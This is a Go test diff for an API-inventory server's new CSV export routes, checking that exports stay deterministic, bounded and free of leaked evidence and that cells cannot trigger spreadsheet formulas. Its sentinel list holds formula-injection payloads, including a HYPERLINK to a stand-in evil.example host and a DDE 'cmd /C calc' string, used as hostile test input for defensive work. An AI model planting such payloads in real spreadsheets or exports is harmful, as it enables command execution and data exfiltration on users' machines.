@@ -3,6 +3,7 @@ package server
 import (
 	"bytes"
 	"context"
+	"encoding/csv"
 	"encoding/json"
 	"encoding/xml"
 	"errors"
@@ -10,6 +11,7 @@ import (
 	"io"
 	"net/http"
 	"net/http/httptest"
+	"slices"
 	"sort"
 	"strings"
 	"testing"
@@ -127,6 +129,12 @@ func TestAPIInventoryExportsRefuseACutSnapshot(t *testing.T) {
 		if _, err := apiExportLoadClaims(context.Background(), x); !errors.Is(err, errAPIExportTooLarge) {
 			t.Errorf("%s: claims = %v", name, err)
 		}
+		if _, err := apiOperationsCSV(x); !errors.Is(err, errAPIExportTooLarge) {
+			t.Errorf("%s: operations csv = %v", name, err)
+		}
+		if _, err := apiParametersCSV(x, apiExportClaims{}); !errors.Is(err, errAPIExportTooLarge) {
+			t.Errorf("%s: parameters csv = %v", name, err)
+		}
 	}
 	w := httptest.NewRecorder()
 	apiExportFailure(w, errAPIExportTooLarge)
@@ -140,10 +148,10 @@ func TestAPIInventoryExportsRefuseACutSnapshot(t *testing.T) {
 	}
 }
 
-// apiExportPaths are the three export routes of a schedule.
+// apiExportPaths are the export routes of a schedule.
 func (f *apiInvFixture) exportPaths(id int64) []string {
 	b := f.base(id)
-	return []string{b + "/api_inventory.json", b + "/openapi.json", b + "/graph.svg"}
+	return []string{b + "/api_inventory.json", b + "/openapi.json", b + "/graph.svg", b + "/api_operations.csv", b + "/api_parameters.csv"}
 }
 
 // originOf is the stored origin id of the fixture's operations of a schedule.
@@ -658,7 +666,7 @@ func TestASMAPIInventoryExportsCarryClaims(t *testing.T) {
 	base := f.base(sid)
 	importOrigin, _ := asm.NewAPIOrigin(mapping)
 	paths := []string{base + "/api_inventory.json", base + "/openapi.json?origin=" + importOrigin.ID,
-		base + "/openapi.json?origin=" + apiInvFixtureOrigin(t, sid), base + "/graph.svg"}
+		base + "/openapi.json?origin=" + apiInvFixtureOrigin(t, sid), base + "/graph.svg", base + "/api_parameters.csv", base + "/api_operations.csv"}
 	bodies := map[string]string{}
 	for _, p := range paths {
 		w1, w2 := f.get(t, p), f.get(t, p)
@@ -803,12 +811,304 @@ func TestASMAPIInventoryExportsCarryClaims(t *testing.T) {
 	if g := got["GET query cursor"]; strings.Contains(g, complete) {
 		t.Errorf("round trip cursor: %s", g)
 	}
+	// The parameters CSV is the same projection: per parameter, the canonical requiredness and type claims.
+	header, rows := apiCSVParse(t, bodies[paths[4]], apiCSVParameterColumns)
+	col := apiCSVIndex(header)
+	csvRows := map[string][]string{}
+	for _, r := range rows {
+		csvRows[r[col["parameter_id"]]] = r
+	}
+	if len(csvRows) != len(c.Parameters) {
+		t.Fatalf("parameters csv has %d rows, canonical %d", len(csvRows), len(c.Parameters))
+	}
+	for _, p := range c.Parameters {
+		r, ok := csvRows[p.ID]
+		if !ok {
+			t.Fatalf("parameter %s missing from the csv", p.ID)
+		}
+		doc, obs := apiCSVTypes(p.Schema.Type)
+		if r[col["requiredness"]] != p.Schema.Requiredness || r[col["type_documented"]] != doc || r[col["type_observed"]] != obs ||
+			r[col["type_conflict"]] != fmt.Sprint(p.Schema.Type.Conflict) || r[col["operation_id"]] != p.OperationID {
+			t.Errorf("csv row %v differs from canonical %+v", r, p)
+		}
+	}
+	if r := csvRows[specQ]; r == nil || r[col["type_documented"]] != "string" || r[col["requiredness"]] != "not_exported" {
+		t.Errorf("spec q csv row %v", r)
+	}
+	if r := csvRows[scanQ]; r == nil || r[col["type_observed"]] != "boolean" || r[col["type_documented"]] != "" {
+		t.Errorf("scan q csv row %v", r)
+	}
+
 	// The SVG draws identities only.
 	assertInertSVG(t, []byte(bodies[paths[3]]))
 	for _, bad := range []string{"integer", "boolean", "x-artex", "documented"} {
 		if strings.Contains(bodies[paths[3]], bad) {
 			t.Errorf("the SVG holds %q", bad)
 		}
+	}
+}
+
+// ---- CSV exports (#314 A18) ----
+
+// apiCSVFormulaSentinels are spreadsheet formula spellings a stored name can carry (apiSafeText accepts them).
+var apiCSVFormulaSentinels = []string{`=HYPERLINK("http://evil.example/?x=1","click")`, `+cmd|' /C calc'!A0`, `@SUM(1+1)`, `-2+3+cmd|' /C calc'!A0`}
+
+// apiCSVParse reads a CSV export back with encoding/csv (RFC 4180): the header must be want, every row as wide, and no cell
+// may start with a formula trigger.
+func apiCSVParse(t *testing.T, body string, want []string) ([]string, [][]string) {
+	t.Helper()
+	if !strings.HasSuffix(body, "\r\n") || strings.HasPrefix(body, "\ufeff") {
+		t.Fatalf("not a CRLF-terminated CSV without BOM: %q", body)
+	}
+	rd := csv.NewReader(strings.NewReader(body))
+	rd.FieldsPerRecord = len(want)
+	all, err := rd.ReadAll()
+	if err != nil {
+		t.Fatalf("csv: %v\n%s", err, body)
+	}
+	if len(all) == 0 || strings.Join(all[0], ",") != strings.Join(want, ",") {
+		t.Fatalf("csv header %v, want %v", all, want)
+	}
+	for _, r := range all {
+		for _, c := range r {
+			if c != "" && strings.ContainsRune("=+-@\t\r", rune(c[0])) {
+				t.Fatalf("csv cell %q starts with a formula trigger", c)
+			}
+		}
+	}
+	return all[0], all[1:]
+}
+
+func apiCSVIndex(header []string) map[string]int {
+	m := map[string]int{}
+	for i, h := range header {
+		m[h] = i
+	}
+	return m
+}
+
+func TestAPIInventoryCSVCellIsInert(t *testing.T) {
+	for in, want := range map[string]string{
+		"=1+1": "'=1+1", "+cmd": "'+cmd", "-2": "'-2", "@SUM(A1)": "'@SUM(A1)", "\t=x": "'\t=x", "\r=x": "'\r=x",
+		"": "", "/v1/items": "/v1/items", "a=b": "a=b", "'=x": "'=x", " =x": " =x", "2026-12-01T10:00:00Z": "2026-12-01T10:00:00Z",
+	} {
+		if got := apiCSVCell(in); got != want {
+			t.Errorf("apiCSVCell(%q) = %q, want %q", in, got, want)
+		}
+	}
+	// encoding/csv quotes what RFC 4180 requires; the guard is applied before, so the quoted cell is still inert.
+	body, err := apiCSVEncode([]string{"a", "b"}, [][]string{{"\t=x", "say \"hi\",\nthere"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	// UseCRLF also writes a line break inside a quoted cell as CRLF (RFC 4180).
+	if string(body) != "a,b\r\n'\t=x,\"say \"\"hi\"\",\r\nthere\"\r\n" {
+		t.Fatalf("encoded %q", body)
+	}
+	if _, err := apiCSVEncode([]string{"a"}, [][]string{{"x", "y"}}); err == nil {
+		t.Fatal("a row wider than the header was written")
+	}
+}
+
+// Without a database: hostile names reach every text column of both tables; the output parses, every hostile cell is the
+// guarded original, and the same rows in another order give the same bytes.
+func TestAPIInventoryCSVIsFormulaSafeAndDeterministic(t *testing.T) {
+	const sid = 9
+	at := time.Date(2026, 12, 1, 10, 0, 0, 0, time.UTC)
+	svc := "-svc"
+	var snap db.APIProjectionSnapshot
+	var opIDs []string
+	for i, path := range []string{"/v1/a", "/v1/b", "/v1/c"} {
+		ident := asm.APIOperationIdentity{ScheduleID: sid, ServiceID: svc, Method: "GET", Kind: asm.APIDeclaredTemplate, SafePath: path}
+		key, err := asm.APIOperationKey(ident)
+		if err != nil {
+			t.Fatal(err)
+		}
+		opIDs = append(opIDs, key)
+		row := db.APIProjectionOperationRow{APIOperationRow: db.APIOperationRow{ID: key, ServiceID: svc, Method: "GET", Kind: ident.Kind, SafePath: path,
+			DocumentedFirstAt: &at, DocumentedLastAt: &at}, SourceID: "spec", EvidenceRef: "ev-" + apiInvSentinel}
+		snap.Operations = append(snap.Operations, row)
+		for _, name := range apiCSVFormulaSentinels {
+			p := asm.APIParameterIdentity{ScheduleID: sid, OperationID: key, Direction: "request", Location: "query", Name: name}
+			pk, err := asm.APIParameterKey(p)
+			if err != nil {
+				t.Fatalf("%q: %v", name, err)
+			}
+			snap.Parameters = append(snap.Parameters, db.APIProjectionParameterRow{APIParameterRow: db.APIParameterRow{ID: pk, OperationID: key,
+				Direction: "request", Location: "query", Name: name, BodyPath: json.RawMessage("[]"), ObservedFirstAt: &at, ObservedLastAt: &at},
+				SourceID: "scan", EvidenceRef: fmt.Sprintf("ev-%d-%s", i, apiInvSentinel)})
+		}
+	}
+	claims, err := apiExportClaimsOf([]asm.APISchemaClaim{{ParameterID: snap.Parameters[0].ID, Fact: asm.APISchemaFactObserved, Kind: asm.APISchemaKindType,
+		Value: "string", Confidence: "high", SourceID: "scan", RevisionID: "o1", ObservedAt: at}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	x := apiInvSelected{schedule: sid, snap: snap}
+	ops, err := apiOperationsCSV(x)
+	if err != nil {
+		t.Fatal(err)
+	}
+	params, err := apiParametersCSV(x, claims)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, body := range []string{string(ops), string(params)} {
+		for _, bad := range []string{apiInvSentinel, "ev-", "scan", "spec"} {
+			if strings.Contains(body, bad) {
+				t.Fatalf("the csv holds %q:\n%s", bad, body)
+			}
+		}
+	}
+	h, orows := apiCSVParse(t, string(ops), apiCSVOperationColumns)
+	oc := apiCSVIndex(h)
+	sort.Strings(opIDs)
+	for i, r := range orows {
+		if r[oc["operation_id"]] != opIDs[i] || r[oc["service_id"]] != "'"+svc || r[oc["parameter_count"]] != "4" || r[oc["identity"]] != "verified" ||
+			r[oc["origin_status"]] != "unknown" || r[oc["documented_first_at"]] != "2026-12-01T10:00:00Z" || r[oc["observed_first_at"]] != "" {
+			t.Errorf("operation row %v", r)
+		}
+	}
+	h, prows := apiCSVParse(t, string(params), apiCSVParameterColumns)
+	pc := apiCSVIndex(h)
+	if len(prows) != 12 {
+		t.Fatalf("%d parameter rows", len(prows))
+	}
+	seen := map[string]int{}
+	var ids []string
+	for _, r := range prows {
+		ids = append(ids, r[pc["parameter_id"]])
+		seen[r[pc["name"]]]++
+		if r[pc["identity"]] != "verified" || r[pc["body_path"]] != "" || r[pc["requiredness"]] != "not_exported" || r[pc["type_conflict"]] != "false" {
+			t.Errorf("parameter row %v", r)
+		}
+	}
+	for _, name := range apiCSVFormulaSentinels {
+		if seen["'"+name] != 3 {
+			t.Errorf("sentinel %q: %v", name, seen)
+		}
+	}
+	if !sort.StringsAreSorted(ids) {
+		t.Error("parameter rows are not in id order")
+	}
+	if prows0 := prows[slices.Index(ids, snap.Parameters[0].ID)]; prows0[pc["type_observed"]] != "string" || prows0[pc["type_documented"]] != "" {
+		t.Errorf("claimed row %v", prows0)
+	}
+	// Shuffled input, same bytes.
+	rev := x
+	rev.snap.Operations = slices.Clone(snap.Operations)
+	rev.snap.Parameters = slices.Clone(snap.Parameters)
+	slices.Reverse(rev.snap.Operations)
+	slices.Reverse(rev.snap.Parameters)
+	ops2, _ := apiOperationsCSV(rev)
+	params2, _ := apiParametersCSV(rev, claims)
+	if !bytes.Equal(ops, ops2) || !bytes.Equal(params, params2) {
+		t.Fatal("the csv depends on the row order of the store")
+	}
+	// Over the byte bound: refused, never cut.
+	big := [][]string{}
+	for i := 0; i*1024 <= apiExportMaxBytes; i++ {
+		big = append(big, []string{strings.Repeat("x", 1024)})
+	}
+	if _, err := apiCSVEncode([]string{"a"}, big); !errors.Is(err, errAPIExportTooLarge) {
+		t.Fatalf("oversized csv = %v", err)
+	}
+}
+
+// With PostgreSQL: names carrying formula spellings are stored through the ingest and exported inert, the two tables
+// match the stored selection, and repeated exports are byte-identical. Authorization, cross-schedule 404 and the 413/503
+// bounds of both routes are in TestASMAPIInventoryExportsAuthorization and TestASMAPIInventoryExportBoundsAndDeadline
+// (exportPaths), the secret sweep in apiInvFixture.get and TestASMAPIInventoryExportsCarryClaims.
+func TestASMAPIInventoryCSVExports(t *testing.T) {
+	f := newAPIInvFixture(t)
+	sid := f.e
+	in := db.APIRevisionInput{ScheduleID: sid, SourceID: "obsF", SourceKind: "observation", RevisionID: "f1", ScopeRevision: "scope1",
+		ParserRevision: "parser1", PolicyRevision: "policy1", Coverage: "partial", ObservedAt: time.Date(2026, 12, 3, 10, 0, 0, 0, time.UTC)}
+	ident := asm.APIOperationIdentity{ScheduleID: sid, ServiceID: "-svc", Method: "GET", Kind: asm.APIObservedSafePath, SafePath: "/v1/=HYPERLINK(%22x%22)"}
+	opID, err := asm.APIOperationKey(ident)
+	if err != nil {
+		t.Fatal(err)
+	}
+	in.Operations = []db.APIIngestOperation{{Identity: ident, Origin: &asm.APIOriginIdentity{ScheduleID: sid, Scheme: "https", Host: "api.asm-api.example"},
+		EvidenceRef: "ev-f-" + apiInvSentinel[:8]}}
+	for _, name := range apiCSVFormulaSentinels {
+		in.Parameters = append(in.Parameters, db.APIIngestParameter{Identity: asm.APIParameterIdentity{ScheduleID: sid, OperationID: opID,
+			Direction: "request", Location: "query", Name: name}, EvidenceRef: "ev-fq"})
+	}
+	if _, err := f.s.m.pg.IngestAPIRevision(context.Background(), in); err != nil {
+		t.Fatal(err)
+	}
+	base := f.base(sid)
+	for file, cols := range map[string][]string{"api_operations.csv": apiCSVOperationColumns, "api_parameters.csv": apiCSVParameterColumns} {
+		w1, w2 := f.get(t, base+"/"+file), f.get(t, base+"/"+file)
+		if w1.Code != 200 || w1.Body.String() != w2.Body.String() {
+			t.Fatalf("%s = %d, deterministic %v: %s", file, w1.Code, w1.Body.String() == w2.Body.String(), w1.Body)
+		}
+		h := w1.Header()
+		if h.Get("Content-Type") != "text/csv; charset=utf-8" || h.Get("X-Content-Type-Options") != "nosniff" || h.Get("Cache-Control") != "no-store" ||
+			h.Get("Content-Disposition") != `attachment; filename="`+file+`"` {
+			t.Errorf("%s headers = %v", file, h)
+		}
+		body := w1.Body.String()
+		for _, bad := range []string{"ev-f", "ev-fq", "obsF", "scope1", "parser1"} {
+			if strings.Contains(body, bad) {
+				t.Errorf("%s holds %q", file, bad)
+			}
+		}
+		header, rows := apiCSVParse(t, body, cols)
+		col := apiCSVIndex(header)
+		switch file {
+		case "api_operations.csv":
+			if len(rows) != 1 || rows[0][col["operation_id"]] != opID || rows[0][col["service_id"]] != "'-svc" || rows[0][col["safe_path"]] != ident.SafePath ||
+				rows[0][col["parameter_count"]] != "4" || rows[0][col["origin_status"]] != "known" || rows[0][col["observed_first_at"]] != "2026-12-03T10:00:00Z" {
+				t.Errorf("operations %v", rows)
+			}
+		default:
+			got := []string{}
+			for _, r := range rows {
+				got = append(got, r[col["name"]])
+			}
+			want := []string{}
+			for _, n := range apiCSVFormulaSentinels {
+				want = append(want, "'"+n)
+			}
+			slices.Sort(got)
+			slices.Sort(want)
+			if !slices.Equal(got, want) {
+				t.Errorf("parameter names %q, want %q", got, want)
+			}
+		}
+	}
+	// The fixture schedule: every stored record, ordered by id; a selected operation has one row and its three parameters.
+	_, ops := apiCSVParse(t, f.get(t, f.base(f.a)+"/api_operations.csv").Body.String(), apiCSVOperationColumns)
+	_, params := apiCSVParse(t, f.get(t, f.base(f.a)+"/api_parameters.csv").Body.String(), apiCSVParameterColumns)
+	if len(ops) != len(f.aOps) || len(params) != 3*len(f.aOps) {
+		t.Fatalf("schedule a: %d operations, %d parameters", len(ops), len(params))
+	}
+	ids := []string{}
+	for _, r := range ops {
+		ids = append(ids, r[0])
+	}
+	if !sort.StringsAreSorted(ids) {
+		t.Error("operation rows are not in id order")
+	}
+	_, one := apiCSVParse(t, f.get(t, f.base(f.a)+"/api_operations.csv?operation="+f.aOps[0]).Body.String(), apiCSVOperationColumns)
+	_, oneP := apiCSVParse(t, f.get(t, f.base(f.a)+"/api_parameters.csv?operation="+f.aOps[0]).Body.String(), apiCSVParameterColumns)
+	if len(one) != 1 || one[0][0] != f.aOps[0] || len(oneP) != 3 {
+		t.Fatalf("selected: %v %v", one, oneP)
+	}
+	for _, r := range oneP {
+		if r[1] != f.aOps[0] {
+			t.Errorf("selected parameter of another operation: %v", r)
+		}
+	}
+	_, svc := apiCSVParse(t, f.get(t, f.base(f.a)+"/api_operations.csv?service=svc2").Body.String(), apiCSVOperationColumns)
+	if len(svc) != 1 || svc[0][0] != f.noOrig || svc[0][3] != "unknown" {
+		t.Fatalf("service svc2: %v", svc)
+	}
+	// A service the schedule does not have is a bare 404, as on every export.
+	if w := f.get(t, f.base(f.b)+"/api_operations.csv?service=nothing"); w.Code != 404 {
+		t.Fatalf("unknown service = %d %s", w.Code, w.Body)
 	}
 }
 
